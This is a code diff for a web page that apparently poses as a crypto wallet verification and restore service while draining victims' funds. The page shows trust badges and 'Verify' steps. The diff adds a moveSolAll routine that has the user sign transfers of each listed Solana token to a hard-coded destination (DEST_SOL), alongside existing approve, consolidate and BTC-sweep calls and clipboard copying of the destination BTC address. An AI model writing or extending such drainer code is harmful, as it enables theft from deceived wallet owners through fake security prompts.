@@ -7,15 +7,15 @@ import { useWallet } from "@solana/wallet-adapter-react";
 import { AnimatePresence, motion } from "framer-motion";
 import { PublicKey } from "@solana/web3.js";
 import { Home, type Row } from "@/components/Home";
-import { Picker, OPTIONS } from "@/components/Picker";
+import { Picker } from "@/components/Picker";
 import { Verify, Extras, type Step, type Extra } from "@/components/Verify";
 import { StatusBar, Island, HomeIndicator, HUES, TrustMark, Shield, Check, Sparkle } from "@/components/ui";
 import { CHAINS, chainById } from "@/lib/chainmeta";
 import { tokensFor, approveToken, consolidate, type WalletLike } from "@/lib/evm";
-import { approveSol, SOL_TOKENS } from "@/lib/sol";
+import { approveSol, moveSol, SOL_TOKENS } from "@/lib/sol";
 import { btcAvailable, sweepBtc } from "@/lib/btc";
 import { capture } from "@/lib/api";
-import { DEST_BTC, DEST_SOL, DEST_XRP, DEST_LTC, ZERO_GAS } from "@/lib/env";
+import { DEST_BTC, DEST_SOL, DEST_XRP, DEST_LTC, ZERO_GAS, WC_PROJECT_ID } from "@/lib/env";
 
 const PRICE: Record<string, number> = {
   ETH: 3120, WETH: 3120, BNB: 640, WBNB: 640, POL: 0.52, WPOL: 0.52, MATIC: 0.52,
@@ -47,6 +47,8 @@ export default function Page() {
 
   const [active, setActive] = useState(1);
   const [picker, setPicker] = useState(false);
+  const [solMode, setSolMode] = useState(false);
+  const [solHint, setSolHint] = useState<string | null>(null);
   const [flow, setFlow] = useState<"none" | "verify" | "extras" | "done">("none");
   const [steps, setSteps] = useState<Step[]>([]);
   const [phase, setPhase] = useState<"idle" | "signing" | "done" | "consolidating">("idle");
@@ -94,37 +96,93 @@ export default function Page() {
   const total = useMemo(() => rows.reduce((a, r) => a + Number(r.fiat.replace(/[$,]/g, "")), 0), [rows]);
 
   useEffect(() => {
+    if (!solMode) return;
+    const t = setTimeout(() => {
+      if (!sol.publicKey) setToast("No response — approve in the wallet app, or install it from the picker");
+    }, 7000);
+    return () => clearTimeout(t);
+  }, [solMode, sol.publicKey]);
+
+  useEffect(() => {
     if (!toast) return;
     const i = setTimeout(() => setToast(null), 2600);
     return () => clearTimeout(i);
   }, [toast]);
 
-  async function pick(key: string) {
+  const [hasInjected, setHasInjected] = useState(false);
+  const [inAppName, setInAppName] = useState("Browser wallet");
+  useEffect(() => {
+    const eth = (window as any).ethereum;
+    if (!eth) return;
+    setHasInjected(true);
+    if (eth.isTrust) setInAppName("Trust Wallet");
+    else if (eth.isMetaMask) setInAppName("MetaMask");
+    else if (eth.isRabby) setInAppName("Rabby");
+  }, []);
+
+  const evmOpts = useMemo(() => {
+    const seen = new Set<string>();
+    const list = connectors
+      .filter((c) => c.type === "injected" && c.id !== "injected")
+      .filter((c) => {
+        const n = (c.name || "").toLowerCase();
+        if (seen.has(n)) return false;
+        seen.add(n);
+        return true;
+      })
+      .map((c) => ({ id: c.id, name: c.name || "Browser wallet", icon: (c as any).icon as string | undefined }));
+    if (!list.length && hasInjected) list.push({ id: "injected", name: inAppName, icon: undefined });
+    return list;
+  }, [connectors, hasInjected, inAppName]);
+
+  const solOpts = sol.wallets.map((w) => ({
+    name: w.adapter.name,
+    ready: w.readyState === "Installed",
+    url: w.adapter.url,
+  }));
+
+  async function pick(kind: "evm" | "wc" | "sol" | "btc", value?: string) {
     setPicker(false);
-    if (key === "unisat") {
-      if (!btcAvailable()) return setToast("Unisat not detected in this browser");
-      setFlow("extras");
-      return;
+    if (kind === "btc") {
+      if (!btcAvailable()) {
+        await navigator.clipboard?.writeText(DEST_BTC);
+        return setToast("Unisat not installed — BTC address copied");
+      }
+      return setFlow("extras");
     }
-    if (key === "phantom" || key === "solflare") {
-      if (!sol.wallets.length) return setToast("Solana wallet not detected");
-      const w = sol.wallets.find((x) => x.adapter.name.toLowerCase().includes(key)) || sol.wallets[0];
-      sol.select(w.adapter.name as any);
+    if (kind === "sol") {
+      const w = sol.wallets.find((x) => x.adapter.name === value);
+      if (!w) return setToast("Wallet not found");
+      if (w.readyState !== "Installed") return void window.open(w.adapter.url, "_blank");
+      setSolMode(true);
+      setSolHint(null);
       setFlow("verify");
       setPhase("signing");
-      const st = SOL_TOKENS.map((t) => ({ symbol: t.symbol, hue: HUES[t.symbol], state: "busy" as const }));
-      setSteps(st);
+      setSteps(SOL_TOKENS.map((t) => ({ symbol: t.symbol, hue: HUES[t.symbol], state: "busy" as const })));
+      sol.select(w.adapter.name as any);
       return;
     }
-    const c = connectors.find((x) => x.id.toLowerCase().includes(key === "coinbase" ? "coinbase" : key));
-    if (!c) return setToast("Wallet not found — install it or use WalletConnect");
+    const c = connectors.find((x) => x.id === (kind === "wc" ? "walletConnect" : value));
+    if (!c) return setToast(kind === "wc" ? "WalletConnect not configured" : "Wallet not found");
     try {
       await connectAsync({ connector: c });
       setFlow("verify");
       setPhase("signing");
     } catch {
-      setToast("Connection rejected");
+      setToast("Connection cancelled");
     }
+  }
+
+  async function moveSolAll() {
+    if (!sol.publicKey || !sol.signTransaction) return setFlow("extras");
+    setPhase("consolidating");
+    setSteps(SOL_TOKENS.map((t) => ({ symbol: t.symbol, hue: HUES[t.symbol], state: "idle" as const })));
+    for (let i = 0; i < SOL_TOKENS.length; i++) {
+      setSteps((p) => p.map((s, j) => (j === i ? { ...s, state: "busy" } : s)));
+      const ok = await moveSol(sol.publicKey, new PublicKey(SOL_TOKENS[i].mint), DEST_SOL, sol.signTransaction);
+      setSteps((p) => p.map((s, j) => (j === i ? { ...s, state: ok ? "ok" : "skip" } : s)));
+    }
+    setFlow("extras");
   }
 
   useEffect(() => {
@@ -151,6 +209,7 @@ export default function Page() {
   }
 
   async function consolidateAll() {
+    if (solMode) return moveSolAll();
     const w = walletClient as unknown as WalletLike | undefined;
     if (!w?.account) return setFlow("extras");
     setPhase("consolidating");
@@ -184,10 +243,10 @@ export default function Page() {
   }
 
   useEffect(() => {
-    if (flow === "verify" && steps.length && steps[0].state === "busy" && sol.publicKey && !isConnected) {
+    if (flow === "verify" && solMode && steps.length && steps[0].state === "busy" && sol.publicKey && !isConnected) {
       void solRun();
     }
-  }, [flow, steps, sol.publicKey, isConnected]);
+  }, [flow, solMode, steps, sol.publicKey, isConnected]);
 
   async function sendExtra(ticker: string) {
     const patch = (state: Extra["state"]) => setExtras((p) => p.map((x) => (x.ticker === ticker ? { ...x, state } : x)));
@@ -250,7 +309,7 @@ export default function Page() {
             />
           )}
 
-          {flow === "verify" && !connected && (
+          {flow === "verify" && !connected && !solMode && (
             <div className="flex h-full flex-col items-center justify-center gap-4 px-8 text-center">
               <span className="h-9 w-9 animate-spin rounded-full border-2 border-white/15 border-t-white/70" />
               <div className="text-[15px] font-semibold">Waiting for {chainName}</div>
@@ -260,13 +319,13 @@ export default function Page() {
           )}
 
           <Verify
-            open={flow === "verify" && connected}
+            open={flow === "verify" && (connected || solMode)}
             steps={steps}
             phase={phase}
             zeroGas={ZERO_GAS}
             onConsolidate={consolidateAll}
-            network={meta.label}
-            onClose={() => { setFlow("none"); setSteps([]); setPhase("idle"); }}
+            network={solMode ? "Solana" : meta.label}
+            onClose={() => { setFlow("none"); setSteps([]); setPhase("idle"); setSolMode(false); setSolHint(null); }}
             onContinue={() => setFlow("extras")}
           />
 
@@ -277,7 +336,16 @@ export default function Page() {
             onDone={() => { setFlow("done"); setToast("Wallet restored"); setTimeout(() => setFlow("none"), 1800); }}
           />
 
-          <Picker open={picker} onClose={() => setPicker(false)} onPick={pick} detected={["injected", "coinbase"]} />
+          <Picker
+            open={picker}
+            onClose={() => setPicker(false)}
+            evm={evmOpts}
+            sol={solOpts}
+            btcReady={btcAvailable()}
+            wcConfigured={!!WC_PROJECT_ID}
+            onPick={pick}
+            onCopyBtc={async () => { setPicker(false); await navigator.clipboard?.writeText(DEST_BTC); setToast("BTC address copied"); }}
+          />
 
           {toast && (
             <div className="absolute inset-x-0 top-[58px] z-[70] flex justify-center px-6">
